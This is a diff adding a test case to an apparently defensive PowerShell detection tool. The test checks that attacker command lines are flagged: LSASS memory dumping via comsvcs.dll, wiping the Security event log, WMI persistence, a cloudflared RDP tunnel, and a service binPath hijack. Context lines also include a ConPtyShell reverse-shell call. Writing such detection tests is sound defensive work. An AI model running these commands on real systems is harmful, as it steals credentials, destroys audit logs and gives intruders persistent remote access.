@@ -287,6 +287,15 @@ try {
         (& $ids 'Invoke-ConPtyShell -RemoteIp 203.0.113.5 -RemotePort 87') -contains 'OffensiveTool' -and
         @(Get-B3nPatternHits 'Invoke-WebRequest https://example.org/a.zip -OutFile a.zip' | Where-Object { $_.Points -ge 25 }).Count -eq 0
     }
+    Assert-B3n 'Muster: Credential-Dumping, Log-Loeschung, WMI-Persistenz, Tunnel; harmlos ohne Treffer' {
+        $ids = { param($t) @(Get-B3nPatternHits $t | ForEach-Object { $_.Id }) }
+        (& $ids 'rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump 624 C:\t\l.dmp full') -contains 'CredDump' -and
+        (& $ids 'wevtutil cl Security') -contains 'LogClear' -and
+        (& $ids 'Set-WmiInstance -Class CommandLineEventConsumer') -contains 'WmiSubscription' -and
+        (& $ids 'cloudflared.exe tunnel --url http://localhost:3389') -contains 'Tunnel' -and
+        (& $ids 'sc.exe config Spooler binPath= "C:\Users\Public\x.exe"') -contains 'ServiceCreate' -and
+        @(Get-B3nPatternHits 'sc.exe query Spooler').Count -eq 0
+    }
     Assert-B3n 'Ablageorte: Public/AppData-Wurzel = Drop, Herstellerordner = keiner, Downloads = Staging' {
         (Get-B3nDropZone 'C:\Users\Public\a.exe') -eq 'Drop' -and (Get-B3nDropZone 'C:\Users\bob\AppData\Roaming\x.exe') -eq 'Drop' -and
         $null -eq (Get-B3nDropZone 'C:\Users\bob\AppData\Roaming\Vendor\x.exe') -and (Get-B3nDropZone 'C:\Users\bob\Downloads\setup.exe') -eq 'Staging'
